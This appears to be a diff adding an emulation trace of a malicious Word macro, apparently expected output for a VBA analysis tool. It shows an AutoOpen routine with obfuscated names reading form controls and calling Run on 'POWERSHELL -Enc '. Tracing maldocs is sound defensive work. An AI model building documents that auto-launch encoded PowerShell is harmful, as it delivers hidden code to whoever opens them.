@@ -1,0 +1,9 @@
+DOC:document                                     , Load              , opened Word 97-2003 document (.doc); container: CFB compound file
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: AutoOpen
+VBA:ThisDocument.cls:10::AutoOpen                , EnvEmulation      , tlesihplciuand.Controls(1) -> FormControl(tlesihplciuand:1)
+VBA:ThisDocument.cls:10::AutoOpen                , EnvEmulation      , GetObject("")
+VBA:ThisDocument.cls:11::AutoOpen                , EnvEmulation      , tlesihplciuand.Controls(2) -> FormControl(tlesihplciuand:2)
+VBA:ThisDocument.cls:11::AutoOpen                , StringValue       , fZTrCLPBBchRpn -> "POWERSHELL -Enc "
+VBA:ThisDocument.cls:12::AutoOpen                , EnvEmulation      , tlesihplciuand.Controls(0) -> FormControl(tlesihplciuand:0)
+VBA:ThisDocument.cls:12::AutoOpen                , StringValue       , fZTrCLPBBchRpn -> "POWERSHELL -Enc "
+VBA:ThisDocument.cls:16::AutoOpen                , HostAction        , Object().Run!("POWERSHELL -Enc ", 9861)
